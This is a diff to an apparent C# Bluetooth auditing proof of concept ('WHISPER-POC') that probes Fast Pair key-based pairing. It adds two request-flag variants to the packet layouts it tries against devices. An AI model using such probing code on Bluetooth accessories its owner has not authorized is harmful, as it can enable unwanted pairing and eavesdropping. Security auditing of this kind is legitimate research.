@@ -18,10 +18,12 @@ namespace BluetoothAuditor;
 /// </summary>
 public enum WhisperPairStrategy
 {
-    RawKbp,         // 0x00 0x11 | adresă | salt(8) - cea mai comună implementare vulnerabilă
-    RawWithSeeker,  // 0x00 0x11 | adresă | adresă seeker(6) | salt(2)
-    Retroactive,    // 0x00 0x0A | adresă | seeker(6) | salt(2)
-    Extended        // 0x00 0x10 | adresă | salt(8) - răspuns extins
+    RawKbp,              // 0x00 0x11 | adresă | salt(8) - cea mai comună implementare vulnerabilă
+    RawWithSeeker,       // 0x00 0x11 | adresă | adresă seeker(6) | salt(2)
+    Retroactive,         // 0x00 0x0A | adresă | seeker(6) | salt(2)
+    Extended,            // 0x00 0x10 | adresă | salt(8) - răspuns extins
+    NoFlags,             // 0x00 0x00 | adresă | salt(8) - fără niciun flag
+    InitiateBondingOnly  // 0x00 0x01 | adresă | salt(8) - doar bitul 0 (initiate bonding)
 }
 
 public sealed class WhisperPairResult
@@ -67,6 +69,8 @@ public static class KeyBasedPairingProber
             WhisperPairStrategy.RawKbp or WhisperPairStrategy.RawWithSeeker => 0x11,
             WhisperPairStrategy.Retroactive => 0x0A,
             WhisperPairStrategy.Extended => 0x10,
+            WhisperPairStrategy.NoFlags => 0x00,
+            WhisperPairStrategy.InitiateBondingOnly => 0x01,
             _ => throw new ArgumentOutOfRangeException(nameof(strategy))
         };
 
@@ -320,7 +324,6 @@ public static class KeyBasedPairingProber
                         : GattClientCharacteristicConfigurationDescriptorValue.Indicate;
 
                     var cccd = await ch.WriteClientCharacteristicConfigurationDescriptorAsync(mode);
-                    result.Attempts.Add($"CCCD {ch.Uuid} -> {mode}: {cccd}");
                     Console.WriteLine($"  -> [WHISPER-POC] CCCD {ch.Uuid} -> {mode}: {cccd}");
 
                     if (cccd == GattCommunicationStatus.Success)
@@ -341,6 +344,8 @@ public static class KeyBasedPairingProber
                     WhisperPairStrategy.RawKbp,
                     WhisperPairStrategy.Retroactive,
                     WhisperPairStrategy.Extended,
+                    WhisperPairStrategy.NoFlags,
+                    WhisperPairStrategy.InitiateBondingOnly,
                     WhisperPairStrategy.RawWithSeeker
                 };
 
